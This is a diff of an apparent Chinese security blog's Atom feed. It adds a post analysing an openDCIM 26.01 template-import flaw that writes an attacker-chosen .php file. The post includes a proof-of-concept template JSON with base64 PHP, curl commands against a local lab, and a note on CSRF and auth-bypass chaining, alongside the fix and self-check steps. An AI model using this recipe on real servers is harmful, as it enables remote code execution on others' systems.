@@ -6,27 +6,19 @@
     <updated>2026-12-31T22:34:28.000Z</updated>
     <category term="Linux内核" />
     <category term="漏洞复现" />
-    <category term="SQL注入" />
-    <category term="认证绕过" />
-    <category term="RCE" />
-    <category term="openDCIM" />
-    <category term="PHP" />
-    <category term="重置" />
     <category term="Adminer" />
     <category term="PostgreSQL" />
     <category term="PDO" />
     <category term="libpq" />
     <category term="OpenSSL" />
     <category term="NUL byte" />
+    <category term="RCE" />
     <category term="漏洞分析" />
     <category term="CVE-2026-133554" />
     <category term="Ash" />
     <category term="Elixir" />
     <category term="授权绕过" />
-    <category term="CVE-2026-159595" />
-    <category term="BlueZ" />
-    <category term="SDP" />
-    <category term="堆越界" />
+    <category term="重置" />
     <category term="CVE-2026-159651" />
     <category term="anacron" />
     <category term="供应链后门" />
@@ -35,13 +27,13 @@
     <category term="BLKSECDISCARD" />
     <category term="页缓存" />
     <category term="块设备" />
+    <category term="CVE-2026-159595" />
+    <category term="BlueZ" />
+    <category term="SDP" />
+    <category term="堆越界" />
     <category term="Cacti" />
     <category term="nginx" />
     <category term="PHP-FPM" />
-    <category term="CVE-2026-160227" />
-    <category term="CodeFever" />
-    <category term="TOTP" />
-    <category term="session" />
     <category term="CVE-2026-161349" />
     <category term="Cua" />
     <category term="OCI" />
@@ -50,33 +42,37 @@
     <category term="CVE-2026-145930" />
     <category term="kTLS" />
     <category term="page-cache" />
-    <category term="CVE-2026-159443" />
-    <category term="facileManager" />
-    <category term="补丁绕过" />
     <category term="CVE-2026-159194" />
     <category term="Forgejo" />
     <category term="Git" />
     <category term="pull_request_target" />
+    <category term="CVE-2026-159443" />
+    <category term="facileManager" />
+    <category term="SQL注入" />
+    <category term="补丁绕过" />
     <category term="Actions" />
     <category term="Gitea" />
     <category term="CVE-2026-142621" />
     <category term="Grafana" />
     <category term="Go" />
     <category term="数据竞争" />
-    <category term="TLS指纹" />
-    <category term="JA4" />
-    <category term="JA3" />
-    <category term="HTTP/2" />
-    <category term="指纹识别" />
+    <category term="CVE-2026-160777" />
+    <category term="HaloPSA" />
+    <category term="认证绕过" />
     <category term="CVE-2026-159626" />
     <category term="HAProxy" />
     <category term="OCSP" />
     <category term="堆溢出" />
     <category term="ASan" />
-    <category term="CVE-2026-159625" />
-    <category term="Kamailio" />
-    <category term="栈溢出" />
-    <category term="SIP" />
+    <category term="TLS指纹" />
+    <category term="JA4" />
+    <category term="JA3" />
+    <category term="HTTP/2" />
+    <category term="指纹识别" />
+    <category term="CVE-2026-160227" />
+    <category term="CodeFever" />
+    <category term="TOTP" />
+    <category term="session" />
     <category term="CVE-2026-162296" />
     <category term="kamal-proxy" />
     <category term="反向代理" />
@@ -86,13 +82,13 @@
     <category term="Kestra" />
     <category term="Micronaut" />
     <category term="管理端口" />
-    <category term="CVE-2026-160222" />
-    <category term="kotori" />
-    <category term="InfluxDB" />
     <category term="CVE-2026-160951" />
     <category term="Memos" />
     <category term="CEL" />
     <category term="SQLite" />
+    <category term="CVE-2026-160222" />
+    <category term="kotori" />
+    <category term="InfluxDB" />
     <category term="CVE-2026-162164" />
     <category term="Meteor" />
     <category term="NoSQL注入" />
@@ -101,6 +97,10 @@
     <category term="Perl" />
     <category term="HTTP" />
     <category term="CVE" />
+    <category term="CVE-2026-159625" />
+    <category term="Kamailio" />
+    <category term="栈溢出" />
+    <category term="SIP" />
     <category term="n8n" />
     <category term="Node.js" />
     <category term="isolated-vm" />
@@ -128,22 +128,22 @@
     <category term="CVE-2026-143945" />
     <category term="V8" />
     <category term="UAF" />
+    <category term="openDCIM" />
     <category term="CVE-2026-162566" />
     <category term="LDAP" />
+    <category term="PHP" />
+    <category term="文件上传" />
     <category term="CVE-2026-107495" />
     <category term="CVE-2026-72896" />
-    <category term="OpenWrt" />
-    <category term="uhttpd" />
-    <category term="libubox" />
-    <category term="越界写" />
     <category term="CVE-2026-162399" />
     <category term="Pacemaker" />
     <category term="resource-agents" />
     <category term="Redis" />
+    <category term="OpenWrt" />
+    <category term="uhttpd" />
+    <category term="libubox" />
+    <category term="越界写" />
     <category term="Parse Server" />
-    <category term="Pendlock" />
-    <category term="免杀对抗" />
-    <category term="环境密钥" />
     <category term="Proxmox" />
     <category term="spiceterm" />
     <category term="CVE-2026-157312" />
@@ -170,6 +170,9 @@
     <category term="CVE-2026-143204" />
     <category term="CVE-2026-143466" />
     <category term="Use-After-Rebirth" />
+    <category term="Pendlock" />
+    <category term="免杀对抗" />
+    <category term="环境密钥" />
     <category term="CVE-2026-160591" />
     <category term="Vim" />
     <category term="modeline" />
@@ -181,9 +184,9 @@
     <category term="更新" />
     <category term="蓝屏" />
     <category term="声音" />
-    <category term="重装" />
     <category term="网络" />
     <category term="线路" />
+    <category term="重装" />
     <entry>
         <id>https://blog.wxl.pw/2026/12/31/parse-server-beforefind-postgres-ne-null-skip/</id>
         <title>Parse Server 的 beforeFind 条件被一个 $ne: null 从 SQL 里跳过</title>
@@ -293,6 +296,103 @@
         <category term="授权绕过" />
         <category term="Parse Server" />
         <updated>2026-12-31T22:34:28.000Z</updated>
+    </entry>
+    <entry>
+        <id>https://blog.wxl.pw/2026/12/31/opendcim-template-import-data-uri-extension-php-write/</id>
+        <title>openDCIM 的模板导入把 data URI 里的类型当成图片后缀，图片目录里多出一个 .php 文件</title>
+        <link rel="alternate" href="https://blog.wxl.pw/2026/12/31/opendcim-template-import-data-uri-extension-php-write/"/>
+        <content type="html">&lt;h2 id=&#34;opendcim-的模板导入把-data-uri-里的类型当成图片后缀图片目录里多出一个-php-文件&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#opendcim-的模板导入把-data-uri-里的类型当成图片后缀图片目录里多出一个-php-文件&#34;&gt;#&lt;/a&gt; openDCIM 的模板导入把 data URI 里的类型当成图片后缀，图片目录里多出一个 .php 文件&lt;/h2&gt;
+&lt;p&gt;openDCIM 的设备模板导出成 JSON 再导回来时，图片字段是 data:image/...;base64,... 这样的串。26.01 的 ImportTemplate () 用正则从这段串里取类型当文件扩展名，再拼进文件名写进 assets/pictures 目录。把类型写成 image/php，落下来的就是一个 36 字节的 .php 文件，请求一下直接执行。26.02 换成了按 finfo 检测出的真实 MIME 取扩展名，同一份 JSON 只回一句 Import Error。&lt;/p&gt;
+&lt;p&gt;下面把 26.01 官方镜像里的实测、两版代码的差别、这段写法从 2018 年留到 26.01 的经过和自查办法列出来。&lt;/p&gt;
+&lt;a id=&#34;more&#34;&gt;&lt;/a&gt;
+&lt;h2 id=&#34;导入模板时文件名里的扩展名是从-data-uri-里抠的&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#导入模板时文件名里的扩展名是从-data-uri-里抠的&#34;&gt;#&lt;/a&gt; 导入模板时，文件名里的扩展名是从 data URI 里抠的&lt;/h2&gt;
+&lt;p&gt;openDCIM 的设备模板页上有个 Import Template 按钮，把导出的 JSON 用 multipart 的 templateFile 字段 POST 回 device_templates.php。JSON 里的 FrontPictureFile、RearPictureFile 是 data:image/...;base64,... 这样的串，导出的函数会把 picturepath 里的图片读出来，用 pathinfo 的扩展名拼成这个格式，所以模板里出现 data URI 是正常用法。导入走 ImportTemplate ()，26.01 里是这么拆的：&lt;/p&gt;
+&lt;figure class=&#34;highlight php&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;// classes/DeviceTemplate.class.php:544 (26.01)&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt;($template-&amp;gt;FrontPictureFile!=&lt;span class=&#34;string&#34;&gt;&amp;#x27;&amp;#x27;&lt;/span&gt; &amp;amp;&amp;amp; preg_match(&lt;span class=&#34;string&#34;&gt;&amp;quot;/^data/i&amp;quot;&lt;/span&gt;,$template-&amp;gt;FrontPictureFile))&amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    preg_match(&lt;span class=&#34;string&#34;&gt;&amp;quot;/image\/([a-zA-Z0-9]&amp;#123;1,5&amp;#125;)/i&amp;quot;&lt;/span&gt;,$template-&amp;gt;FrontPictureFile,$ext_matches);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    ...&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    $frontfilename=filter_var(&lt;span class=&#34;string&#34;&gt;&amp;quot;&lt;span class=&#34;subst&#34;&gt;&amp;#123;$templatefile-&amp;gt;ManufacturerID&amp;#125;&lt;/span&gt;.&lt;span class=&#34;subst&#34;&gt;&amp;#123;$templatefile-&amp;gt;ManufacturerName&amp;#125;&lt;/span&gt;-&lt;span class=&#34;subst&#34;&gt;&amp;#123;$templatefile-&amp;gt;Model&amp;#125;&lt;/span&gt;-FRONT.&lt;span class=&#34;subst&#34;&gt;&amp;#123;$ext_matches[1]&amp;#125;&lt;/span&gt;&amp;quot;&lt;/span&gt;, FILTER_SANITIZE_STRING, FILTER_FLAG_NO_ENCODE_QUOTES | FILTER_FLAG_STRIP_LOW);&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;正则从 data URI 里取到 MIME 的类型部分，直接当文件名后缀。 &lt;code&gt;data:image/php;base64,&lt;/code&gt;  拿到的就是 php，文件名是  &lt;code&gt;&amp;#123;ManufacturerID&amp;#125;.&amp;#123;ManufacturerName&amp;#125;-&amp;#123;Model&amp;#125;-FRONT.php&lt;/code&gt; 。等模板、slot、port 都建完，函数结尾把 base64 解码的字节写进 picturepath（默认 assets/pictures/）：&lt;/p&gt;
+&lt;figure class=&#34;highlight php&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;// classes/DeviceTemplate.class.php:673-676 (26.01)&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$path=$config-&amp;gt;ParameterArray[&lt;span class=&#34;string&#34;&gt;&amp;#x27;picturepath&amp;#x27;&lt;/span&gt;];&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt;($front_file &amp;amp;&amp;amp; !is_file($path.DIRECTORY_SEPARATOR.$frontfilename))&amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    file_put_contents($path.DIRECTORY_SEPARATOR.$frontfilename, $front_file);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;模板记录里的 FrontPictureFile 存的是刚拼出来的文件名，页面用 picturepath 拼  &lt;code&gt;&amp;lt;img src&amp;gt;&lt;/code&gt; ，于是得到一个 web 根下 assets/pictures/1.xxx-FRONT.php 的地址，能访问到就能执行。RearPictureFile 走的是同一段正则、同一套写法。&lt;/p&gt;
+&lt;h2 id=&#34;导入过程中还发生了什么&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#导入过程中还发生了什么&#34;&gt;#&lt;/a&gt; 导入过程中还发生了什么&lt;/h2&gt;
+&lt;p&gt;json_decode 之后，ManufacturerName 先拿去查厂商，没有就新建一个；接着  &lt;code&gt;foreach($template as $prop =&amp;gt; $val)&amp;#123; $template-&amp;gt;$prop=$templatefile-&amp;gt;$prop; &amp;#125;&lt;/code&gt;  把 JSON 里的每个字段灌进 DeviceTemplate 对象，然后才是前面那段 data URI 的处理；再往后是 CreateTemplate ()、slots、ports、powerports 依次入库，结尾写图片文件。&lt;/p&gt;
+&lt;p&gt;顺序上有两点会卡人。CreateTemplate () 失败的时候（最常见是同厂商同型号的模板已经存在）函数会直接 return，图片那两行根本走不到，所以每次试都要换一个 Model 或 ManufacturerName。另外写文件前会先 is_file () 看一眼，目标同名文件已存在就跳过、不覆盖，一个名字只能用一次。&lt;/p&gt;
+&lt;p&gt;拿到的文件名里，ManufacturerID 是整数，ManufacturerName 和 Model 来自 JSON，中间只过了一遍 FILTER_SANITIZE_STRING 和空格换连字符，没有一个字符取自 URL 参数，所以不用考虑转义，能写什么就是什么。&lt;/p&gt;
+&lt;h2 id=&#34;官方镜像里打一遍&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#官方镜像里打一遍&#34;&gt;#&lt;/a&gt; 官方镜像里打一遍&lt;/h2&gt;
+&lt;p&gt;靶场用官方镜像 opendcim/opendcim:26.01（Apache、PHP 8.1、MariaDB 10.11），按 wiki 的方式装完，用 dcim 账号登录。模板 JSON 里只动 ManufacturerName、Model 和 FrontPictureFile 三个字段：&lt;/p&gt;
+&lt;figure class=&#34;highlight json&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;ManufacturerName&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;AcmePOC&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;Model&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;RCE2&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;Height&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;Weight&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;Wattage&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;DeviceType&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;Server&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;PSCount&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;0&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;NumPorts&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;0&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;Notes&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;FrontPictureFile&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;data:image/php;base64,PD9waHAgZWNobyAnUE9DX1JDRV8yNjAxOicuKDcqNyk7ID8+&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;RearPictureFile&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;ChassisSlots&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;0&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;RearChassisSlots&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;0&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;SNMPVersion&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;2c&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;GlobalID&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;0&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;slots&amp;quot;&lt;/span&gt;:[],&lt;span class=&#34;attr&#34;&gt;&amp;quot;ports&amp;quot;&lt;/span&gt;:[]&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;带 WriteAccess 的 cookie 之后，两个请求就够，字段名 templateFile 的 Content-Type 写什么无所谓：&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;curl -b cookie.txt -F &lt;span class=&#34;string&#34;&gt;&amp;#x27;templateFile=@poc.json;type=text/xml&amp;#x27;&lt;/span&gt; http://127.0.0.1:8082/device_templates.php&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;curl -i http://127.0.0.1:8082/assets/pictures/1.AcmePOC-RCE2-FRONT.php&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;POST 到 /device_templates.php 返回 Template File Imported，assets/pictures/ 下面多出 1.AcmePOC-RCE2-FRONT.php（36 字节），GET 它输出  &lt;code&gt;POC_RCE_2601:49&lt;/code&gt; 。把类型串换成 image/phtml，文件名就成了 .phtml，官方镜像的 Apache 同样会执行。同一个请求换成合法的 data:image/png;base64，落下来的是 1.AcmePOC-Png1-FRONT.png，GET 回 200、image/png、70 字节，改写类型串和正常导图片走的是同一条代码路径。&lt;/p&gt;
+&lt;p&gt;有个前置条件要说清楚：picturepath 的目录得存在，而且 www-data 可写。镜像全新装完没有 assets/pictures 这个目录，preflight.inc.php 把它列在要检查的目录清单里，但不负责建。目录不在的时候，导入照样回 Template File Imported，模板也进了库，file_put_contents 那一步静默失败，什么都没有写，Apache 的 error.log 里也没留下记录。所以这条链要求对方上线过图片，或者目录被手工建过。上传设备图片走的是 uploadifive.php 那条路，token 校验和它自己的检查都在，目标和 ImportTemplate 是同一个目录，把图片功能用过一次的部署就满足了这一点。26.02 对写不进去的情况改成报 Import Warning，log 里是 Front image could not be saved。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798754852844-ynqhz-fig1.png?v=1&#34; alt=&#34;模板导入：data URI 里的类型被当成扩展名，一路写到 assets/pictures 下的 .php&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;谁能碰这个功能&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#谁能碰这个功能&#34;&gt;#&lt;/a&gt; 谁能碰这个功能&lt;/h2&gt;
+&lt;p&gt;device_templates.php 第 46 行的门槛只有 $person-&amp;gt;WriteAccess，带 WriteAccess 的账号都行，不要求 SiteAdmin。同一个文件第 75 行的上传检查写成了 $_FILES [&#39;templateFile&#39;][&#39;type&#39;]=&#39;text/xml&#39;，单等号，在 PHP 里是赋值，条件永远成立，Content-Type 写什么都不影响这个分支。页面 HTML 里那个 token 是给 uploadifive 图片上传用的，导入这条分支从头到尾没有读过 token，所以一个带着 WriteAccess 的登录态，被诱导提交一个跨站表单也能触发这次导入。把这条链接在默认 LDAP 口令那条路径（&lt;a href=&#34;https://blog.wxl.pw/2026/12/31/opendcim-ldap-debug-password-default-2602/&#34;&gt;前一篇&lt;/a&gt;）后面，就是从没有登录到写文件执行。&lt;/p&gt;
+&lt;h2 id=&#34;2602-换成按-mime-取后缀&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#2602-换成按-mime-取后缀&#34;&gt;#&lt;/a&gt; 26.02 换成按 MIME 取后缀&lt;/h2&gt;
+&lt;p&gt;26.02 的 release notes 里有一行 Security fix for hostile device templates，对应提交是 11ef6307（2026-11-21），只改了 classes/DeviceTemplate.class.php。核心是新增的 ValidateImportImage ()（Front、Rear 两段重复代码也顺手合成了一个 foreach）；ImportTemplate 开头还补了 is_object ($templatefile) 和 isset 检查，坏 JSON 回 Template file is not valid。&lt;/p&gt;
+&lt;figure class=&#34;highlight php&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;// 26.02, classes/DeviceTemplate.class.php:754&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$allowed = &lt;span class=&#34;keyword&#34;&gt;array&lt;/span&gt;(&lt;span class=&#34;string&#34;&gt;&amp;#x27;image/jpeg&amp;#x27;&lt;/span&gt;=&amp;gt;&lt;span class=&#34;string&#34;&gt;&amp;#x27;jpg&amp;#x27;&lt;/span&gt;,&lt;span class=&#34;string&#34;&gt;&amp;#x27;image/png&amp;#x27;&lt;/span&gt;=&amp;gt;&lt;span class=&#34;string&#34;&gt;&amp;#x27;png&amp;#x27;&lt;/span&gt;,&lt;span class=&#34;string&#34;&gt;&amp;#x27;image/gif&amp;#x27;&lt;/span&gt;=&amp;gt;&lt;span class=&#34;string&#34;&gt;&amp;#x27;gif&amp;#x27;&lt;/span&gt;,&lt;span class=&#34;string&#34;&gt;&amp;#x27;image/svg+xml&amp;#x27;&lt;/span&gt;=&amp;gt;&lt;span class=&#34;string&#34;&gt;&amp;#x27;svg&amp;#x27;&lt;/span&gt;);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt;(!preg_match(&lt;span class=&#34;string&#34;&gt;&amp;#x27;#^data:image/[a-z0-9.+-]&amp;#123;1,20&amp;#125;;base64,([A-Za-z0-9+/=\s]+)$#i&amp;#x27;&lt;/span&gt;, $dataUri, $m)) &lt;span class=&#34;keyword&#34;&gt;return&lt;/span&gt; __(&lt;span class=&#34;string&#34;&gt;&amp;#x27;Invalid image data in template file&amp;#x27;&lt;/span&gt;);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$bytes = base64_decode($m[&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;], &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$mime = (&lt;span class=&#34;keyword&#34;&gt;new&lt;/span&gt; finfo(FILEINFO_MIME_TYPE))-&amp;gt;buffer($bytes);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt;(!&lt;span class=&#34;keyword&#34;&gt;isset&lt;/span&gt;($allowed[$mime])) &lt;span class=&#34;keyword&#34;&gt;return&lt;/span&gt; __(&lt;span class=&#34;string&#34;&gt;&amp;#x27;Unsupported image type in template file&amp;#x27;&lt;/span&gt;);&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;它把 data URI 的形状用正则卡死，strict base64 解码、超过 2MB 拒，用 finfo 读真实 MIME 只放 jpeg、png、gif、svg 四种，非 SVG 的要过 getimagesizefromstring 的 MIME 对比，SVG 还过 enshrined/svgSanitize。文件名只用白名单字符加检测出的扩展名（&lt;span class=&#34;katex&#34;&gt;&lt;span class=&#34;katex-mathml&#34;&gt;&lt;math xmlns=&#34;http://www.w3.org/1998/Math/MathML&#34;&gt;&lt;semantics&gt;&lt;mrow&gt;&lt;mi&gt;a&lt;/mi&gt;&lt;mi&gt;l&lt;/mi&gt;&lt;mi&gt;l&lt;/mi&gt;&lt;mi&gt;o&lt;/mi&gt;&lt;mi&gt;w&lt;/mi&gt;&lt;mi&gt;e&lt;/mi&gt;&lt;mi&gt;d&lt;/mi&gt;&lt;mo stretchy=&#34;false&#34;&gt;[&lt;/mo&gt;&lt;/mrow&gt;&lt;annotation encoding=&#34;application/x-tex&#34;&gt;allowed[&lt;/annotation&gt;&lt;/semantics&gt;&lt;/math&gt;&lt;/span&gt;&lt;span class=&#34;katex-html&#34; aria-hidden=&#34;true&#34;&gt;&lt;span class=&#34;base&#34;&gt;&lt;span class=&#34;strut&#34; style=&#34;height:1em;vertical-align:-0.25em;&#34;&gt;&lt;/span&gt;&lt;span class=&#34;mord mathdefault&#34;&gt;a&lt;/span&gt;&lt;span class=&#34;mord mathdefault&#34; style=&#34;margin-right:0.01968em;&#34;&gt;l&lt;/span&gt;&lt;span class=&#34;mord mathdefault&#34; style=&#34;margin-right:0.01968em;&#34;&gt;l&lt;/span&gt;&lt;span class=&#34;mord mathdefault&#34;&gt;o&lt;/span&gt;&lt;span class=&#34;mord mathdefault&#34; style=&#34;margin-right:0.02691em;&#34;&gt;w&lt;/span&gt;&lt;span class=&#34;mord mathdefault&#34;&gt;e&lt;/span&gt;&lt;span class=&#34;mord mathdefault&#34;&gt;d&lt;/span&gt;&lt;span class=&#34;mopen&#34;&gt;[&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;mime]），写入挪到 realpath (picturepath) 里用 fopen (&#39;xb&#39;)，写不进会报 Import Warning 和 Front image could not be saved。同一份 JSON 打 26.02 的 /device_templates.php，回的是 Import Error，log 里是 Unsupported image type in template file。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798754861761-il56d-fig3.png?v=1&#34; alt=&#34;26.02 ValidateImportImage() 的五道检查，按 finfo 检出的 MIME 取扩展名&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;存在了多久&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#存在了多久&#34;&gt;#&lt;/a&gt; 存在了多久&lt;/h2&gt;
+&lt;p&gt;git log -S 能翻到这段 data URI 解析的出处：60dc8efb，2018-01-27 的 Initial commit for changing out the import/export functions。之后 2018-09 的 #976 把 picturepath 改成可配置，2019-04 的 c8d27894 改了文件名里非法字符的处理，取扩展名这一段没动过。26.01 的提交停在 2026-10-26（d0225ec），26.02 是 2026-12-23 发的（4f66a78）。2018 年到 26.01 之间发布的版本都是这个写法，26.02 才开始校验真实类型，中间这些年没有别的提交动过取扩展名的那几行。修它的提交说明里写的是 Add in better file validation to prevent unwanted garbage from being able to be uploaded by things like ARTEX。release note 只有这一句，没有单独的 GHSA 或 CVE，也没搜到公开的复现或分析。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798754857308-lzs7a-fig2.png?v=1&#34; alt=&#34;取扩展名的几行从 2018 年放到 26.01：60dc8efb 引入，11ef6307 修掉&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;自查&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#自查&#34;&gt;#&lt;/a&gt; 自查&lt;/h2&gt;
+&lt;p&gt;看版本，26.02 之前的都在影响范围里。在 device_templates 页面导出一份模板，FrontPictureFile 是 data:image/... 开头就说明这一版的导入导出走的就是这个格式。看目录，assets/pictures 下应该只有 jpg、png、gif、svg 四种后缀，出现 .php、.phtml 这类先查出来历，用 find 扫一遍最快。看库，fac_DeviceTemplate 里 FrontPictureFile 或 RearPictureFile 以 .php 结尾的记录就是导入留下的痕迹。能升级就升到 26.02，暂时升不了的，把 ImportTemplate 里取扩展名的那行换成固定白名单也行。&lt;/p&gt;
+</content>
+        <category term="RCE" />
+        <category term="openDCIM" />
+        <category term="PHP" />
+        <category term="文件上传" />
+        <updated>2026-12-31T22:11:02.000Z</updated>
+    </entry>
+    <entry>
+        <id>https://blog.wxl.pw/2026/12/31/halo2shell-cve-2026-160777-halopsa-slack-import-sqllookup-system/</id>
